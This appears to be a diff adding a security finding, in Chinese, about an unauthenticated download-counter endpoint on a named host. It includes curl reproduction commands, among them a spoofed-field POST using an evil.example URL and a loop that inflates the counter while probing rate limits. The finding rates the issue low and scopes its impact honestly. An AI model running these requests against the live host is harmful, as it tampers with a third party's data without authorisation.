@@ -1,0 +1,46 @@
+## 入口
+- https://50.zz2027.xyz/api/app/download
+- GET 返回展示用统计：`{"today":6,"total":1055,...}`（字段名以实际回显为准）
+- POST 无需任何认证头即可受理，返回 `{"ok":true}` 并使计数自增
+
+## 复现
+```bash
+H='https://50.zz2027.xyz'
+
+# ① 基线：先读当前计数
+curl -sk --noproxy '*' "$H/api/app/download"
+
+# ② 主判据：零认证 POST（不带 Cookie / Authorization）
+curl -sk --noproxy '*' -X POST -H 'Content-Type: application/json' -d '{}' \
+  "$H/api/app/download" -w '\n[%{http_code} %{size_download}]\n'
+#   命中：200 {"ok":true}
+
+# ③ 回读：today/total 自增
+curl -sk --noproxy '*' "$H/api/app/download"
+
+# ④ 客户端字段是否被采信（本实例结论：被忽略）
+curl -sk --noproxy '*' -X POST -H 'Content-Type: application/json' \
+  -d '{"version":"9.9.9","url":"https://evil.example/x.apk","forwarded":"1.2.3.4"}' \
+  "$H/api/app/download"
+#   → 仍 {"ok":true}，回读计数只 +1，version/url/forwarded 不落库
+
+# ⑤ 频控探测：连续 10~20 发，观察是否出现 429
+for i in $(seq 1 10); do
+  curl -sk --noproxy '*' -o /dev/null -w "$i %{http_code}\n" -X POST "$H/api/app/download"
+done
+#   实测：无 429、无锁定，计数线性增长
+```
+
+## 判定标准
+1. 零认证 POST 返回受理成功；
+2. GET 展示计数随匿名 POST 单调递增；
+3. 客户端可控字段（version/url/forwarded）未被写入任何可回读的位置。
+
+## 影响边界（如实）
+- 仅污染展示型下载统计（today/total），未发现业务结算、发券或下发链路依赖该计数；
+- 定级 low；不要写成"任意文件上传/下载劫持"；
+- 若后续发现该计数被用于分润/发奖/风控阈值，则可升级——需另行取证。
+
+## 常见坑
+- 只打 GET 会以为"接口本来就是公开读"；必须做 POST 前后计数差；
+- 走代理/缓存时计数可能命中 CDN 缓存，回读要用 cache-buster 参数或 --resolve 打源站。
